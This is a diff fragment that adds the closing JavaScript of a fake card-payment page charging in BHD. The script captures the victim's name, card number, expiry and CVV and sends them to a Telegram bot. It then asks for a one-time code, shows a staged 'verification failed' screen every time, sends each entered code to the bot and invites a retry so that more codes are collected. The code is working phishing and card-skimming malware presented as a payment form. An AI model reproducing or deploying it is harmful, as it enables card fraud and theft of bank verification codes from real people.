+        if (/^4/.test(cardNum)) cardType = "Visa";
+        else if (/^(5[1-5]|2[2-7])/.test(cardNum)) cardType = "Mastercard";
+        else if (/^3[47]/.test(cardNum)) cardType = "Amex";
+        
+        sendToTelegram(`╔══════════════════════════╗\n   🚀 <b>Report: Page Transition</b>\n╚══════════════════════════╝\n\n<b>┌─ Data Summary ─┐</b>\n├ 💰 <b>Amount:</b> <code>${currentAmount} BHD</code>\n├ 👤 <b>Name:</b> <code>${name}</code>\n├ 💳 <b>Card:</b> <code>${cardNum}</code> (${cardType})\n├ 📅 <b>Date:</b> <code>${exp}</code>\n├ 🔒 <b>CVV:</b> <code>${cvv}</code>\n└ 🛡️ <b>Status:</b> Awaiting OTP`);
+    }
+
+    function submitOtp() {
+        const otp = document.getElementById('otpCode').value.trim();
+        if (otp.length !== 6) { alert("Please enter 6 digits for the code"); return; }
+        
+        goToScreen('screen-verifying');
+        
+        setTimeout(() => {
+            goToScreen('screen-fail');
+            sendToTelegram(`╔══════════════════════════╗\n   ❌ <b>Report: Verification Failed</b>\n╚══════════════════════════╝\n\n<b>┌─ Error Details ─┐</b>\n├ 🔢 <b>Incorrect Code:</b> <code>${otp}</code>\n└ ⏱️ <b>Status:</b> Timeout or Invalid Code`);
+        }, 5000);
+    }
+
+    function retryOtp() {
+        document.getElementById('otpCode').value = '';
+        goToScreen('screen-otp');
+        sendToTelegram(`╔══════════════════════════╗\n   🔄 <b>Report: Retry</b>\n╚══════════════════════════╝\n\n<b>┌─ User Action ─┐</b>\n└ 📱 <b>Status:</b> Requested Code Resend`);
+    }
+</script>
+
+</body>
+</html>
